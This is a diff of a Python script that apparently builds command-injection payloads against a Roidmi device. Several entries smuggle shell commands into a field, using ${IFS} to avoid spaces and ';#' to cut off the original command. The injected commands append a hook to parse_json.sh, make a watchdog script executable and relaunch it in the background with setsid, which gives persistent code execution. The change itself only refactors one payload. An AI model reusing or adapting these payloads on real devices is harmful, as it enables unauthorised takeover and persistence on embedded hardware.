@@ -261,9 +261,10 @@ def main():
                 "cat${{IFS}}/data/bin/pj.hook>>/data/bin/parse_json.sh;"
                 "chmod${{IFS}}+x${{IFS}}/oem/bin/roidmi-watchdog.sh;#", "==K5A=="),
         ("k5b", f"k5b;echo${{IFS}}==K5B==>{VOICE_CONF};"
-                "ps|grep${{IFS}}roidmi-watchdog|grep${{IFS}}-v${{IFS}}grep|grep${{IFS}}-q${{IFS}}.||"
-                "(setsid${{IFS}}/bin/busybox${{IFS}}sh${{IFS}}/oem/bin/roidmi-watchdog.sh"
-                "${{IFS}}>/dev/null${{IFS}}2>&1${{IFS}}&);#", "==K5B=="),
+                "W=/oem/bin/roidmi-watchdog.sh;"
+                "ps|grep${{IFS}}$W|grep${{IFS}}-v${{IFS}}grep|grep${{IFS}}-q${{IFS}}.||"
+                "(setsid${{IFS}}/bin/busybox${{IFS}}sh${{IFS}}$W${{IFS}}>/dev/null${{IFS}}2>&1${{IFS}}&);#",
+         "==K5B=="),
         ("k6", f"k6;echo${{IFS}}==K6==>{VOICE_CONF};"
                "cp${{IFS}}/userdata/cfg/music/default/girl_en${{IFS}}/userdata/cfg/music/girl_en;"
                f"echo${{IFS}}{b64(chr(123) + chr(34) + 'voip_cur' + chr(34) + ' : ' + chr(34) + 'girl_en' + chr(34) + chr(125))}"
